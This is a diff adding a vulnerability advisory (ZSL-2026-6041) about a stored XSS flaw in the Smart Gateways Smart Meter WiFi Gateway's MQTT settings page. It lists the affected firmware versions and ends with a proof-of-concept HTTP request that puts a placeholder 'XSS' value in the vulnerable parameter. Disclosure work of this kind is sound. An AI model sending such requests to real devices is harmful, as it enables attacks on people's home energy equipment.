@@ -1,0 +1,58 @@
+
+Smart Gateways Smart Meter Gateway v2026120201 (GET) Stored XSS
+
+
+Vendor: Smart Gateways B.V.
+Product web page: https://www.smartgateways.nl
+Affected version: Firmware: 2026120201 (DSMR4+5)
+                            2026100601
+                            2026060802 (DSMR4+5)
+                            2026022501
+                            2025070303 (DSMR2)
+                            2025070302 (DSMR4+5)
+                            2024012301
+                            2023110101 (DSMR4+5-DISPLAY)
+                            2023032201
+
+Summary: Introducing the Smart Meter WiFi Gateway – your ultimate
+energy consumption manager! Keep track of your energy usage and
+monitor your solar panels' production with ease. With its cutting-edge
+features, you can now detect standby consumers and even keep tabs
+on your car's charging station consumption. Take your energy-saving
+game to the next level by seamlessly connecting the Smart Meter WiFi
+Gateway to your home automation system. Get instant access to valuable
+insights and discover areas where you can save more energy and reduce
+your carbon footprint. Just connect the gateway to your smart meter
+and login to the online dashboard on your phone, tablet or macbook.
+
+Desc: The device suffers from a stored XSS vulnerability. Input passed
+to the GET parameter 'custom_MQTT_SERVER_input' via get_mqtt_settings,
+is not sanitized allowing the attacker to execute HTML code into user's
+browser session on the affected site.
+
+Tested on: webserver
+
+
+Vulnerability discovered by Gjoko 'LiquidWorm' Krstic
+                            @zeroscience
+
+
+Advisory ID: ZSL-2026-6041
+Advisory URL: https://www.zeroscience.mk/#/advisories/ZSL-2026-6041
+
+
+30.09.2026
+
+--
+
+
+GET /get_mqtt_settings?custom_MQTT_SERVER_input=XSS&custom_MQTT_SERVERPORT_input=1883&custom_MQTT_USERNAME_input=admin&custom_MQTT_KEY_input=MQTTKljuch&custom_MQTT_PREFIX_input=ku&custom_MQTT_INTERVAL_input=25 HTTP/1.1
+Host: 8.7.6.5:8051
+Authorization: Digest username="admin", realm="...
+Accept-Language: en-US,en;q=0.9
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/2026.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://8.7.6.5:8051/change_mqtt?
+Accept-Encoding: gzip, deflate, br
+Connection: keep-alive
